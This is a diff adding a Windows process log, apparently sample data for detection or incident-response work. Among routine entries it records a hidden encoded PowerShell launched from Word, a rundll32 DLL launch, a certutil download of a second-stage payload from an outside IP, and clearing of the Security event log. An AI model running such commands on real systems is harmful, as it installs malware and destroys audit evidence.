@@ -1,0 +1,28 @@
+2026-12-30T03:00:05Z host=WIN-SRV-15 user=j.patel pid=1802 parent=services.exe proc=MsMpEng.exe signer=Microsoft status=OK project=deploy-api
+2026-12-30T03:00:41Z host=WIN-SRV-15 user=j.patel pid=1842 parent=code.exe proc=python.exe signer=PythonSoftware status=OK project=deploy-api
+2026-12-30T03:01:13Z host=WIN-SRV-15 user=j.patel pid=1886 parent=explorer.exe proc=OUTLOOK.EXE signer=Microsoft status=OK project=deploy-api
+2026-12-30T03:01:49Z host=WIN-SRV-15 user=j.patel pid=1917 parent=explorer.exe proc=msedge.exe signer=Microsoft status=OK project=deploy-api
+2026-12-30T03:02:28Z host=WIN-SRV-15 parent=services.exe proc=monitor_agent.exe signer=Internal msg="heartbeat ok"
+2026-12-30T03:03:03Z host=WIN-SRV-15 user=j.patel pid=1971 parent=services.exe proc=SearchIndexer.exe signer=Microsoft status=OK project=deploy-api
+2026-12-30T03:03:39Z host=WIN-SRV-15 user=j.patel pid=2009 parent=services.exe proc=svchost.exe signer=Microsoft status=OK project=deploy-api
+2026-12-30T03:04:16Z host=WIN-SRV-15 user=j.patel pid=2036 parent=services.exe proc=SearchIndexer.exe signer=Microsoft status=OK project=deploy-api
+2026-12-30T03:04:50Z host=WIN-SRV-15 user=j.patel pid=2055 parent=explorer.exe proc=code.exe signer=Microsoft status=OK project=deploy-api
+2026-12-30T03:05:25Z host=WIN-SRV-15 user=j.patel pid=2099 parent=explorer.exe proc=OUTLOOK.EXE signer=Microsoft status=OK project=deploy-api
+2026-12-30T03:06:05Z host=WIN-SRV-15 user=j.patel pid=2114 parent=code.exe proc=python.exe signer=PythonSoftware status=OK project=deploy-api
+2026-12-30T03:06:36Z host=WIN-SRV-15 parent=helpdesk_script.ps1 proc=whoami.exe signer=Microsoft args="/user"
+2026-12-30T03:07:14Z host=WIN-SRV-15 user=j.patel pid=2184 parent=explorer.exe proc=code.exe signer=Microsoft status=OK project=deploy-api
+2026-12-30T03:07:51Z host=WIN-SRV-15 user=j.patel pid=2225 parent=explorer.exe proc=code.exe signer=Microsoft status=OK project=deploy-api
+2026-12-30T03:08:27Z host=WIN-SRV-15 user=j.patel pid=2245 parent=services.exe proc=SearchIndexer.exe signer=Microsoft status=OK project=deploy-api
+2026-12-30T03:09:02Z host=WIN-SRV-15 user=j.patel pid=2290 parent=services.exe proc=MsMpEng.exe signer=Microsoft status=OK project=deploy-api
+2026-12-30T03:09:36Z host=WIN-SRV-15 parent=winword.exe proc=powershell.exe args="-nop -w hidden -enc <redacted_blob>"
+2026-12-30T03:10:12Z host=WIN-SRV-15 parent=powershell.exe proc=rundll32.exe args="C:\ProgramData\helper.dll,Start"
+2026-12-30T03:10:48Z host=WIN-SRV-15 parent=services.exe proc=monitor_agent.exe signer=Internal msg="heartbeat ok"
+2026-12-30T03:11:24Z host=WIN-SRV-15 parent=cmd.exe proc=certutil.exe args="-urlcache -split -f http://91.214.124.95/stage2.bin"
+2026-12-30T03:12:03Z host=WIN-SRV-15 user=j.patel pid=2424 parent=explorer.exe proc=OUTLOOK.EXE signer=Microsoft status=OK project=deploy-api
+2026-12-30T03:12:36Z host=WIN-SRV-15 parent=cmd.exe proc=wevtutil.exe args="wevtutil cl Security"
+2026-12-30T03:13:15Z host=WIN-SRV-15 user=j.patel pid=2484 parent=explorer.exe proc=Teams.exe signer=Microsoft status=OK project=deploy-api
+2026-12-30T03:13:48Z host=WIN-SRV-15 user=j.patel pid=2517 parent=code.exe proc=git.exe signer=GitForWindows status=OK project=deploy-api
+2026-12-30T03:14:29Z host=WIN-SRV-15 user=j.patel pid=2569 parent=code.exe proc=python.exe signer=PythonSoftware status=OK project=deploy-api
+2026-12-30T03:15:05Z host=WIN-SRV-15 parent=services.exe proc=monitor_agent.exe signer=Internal msg="heartbeat ok"
+2026-12-30T03:15:37Z host=WIN-SRV-15 user=j.patel pid=2629 parent=explorer.exe proc=msedge.exe signer=Microsoft status=OK project=deploy-api
+2026-12-30T03:16:13Z host=WIN-SRV-15 user=j.patel pid=2647 parent=explorer.exe proc=msedge.exe signer=Microsoft status=OK project=deploy-api
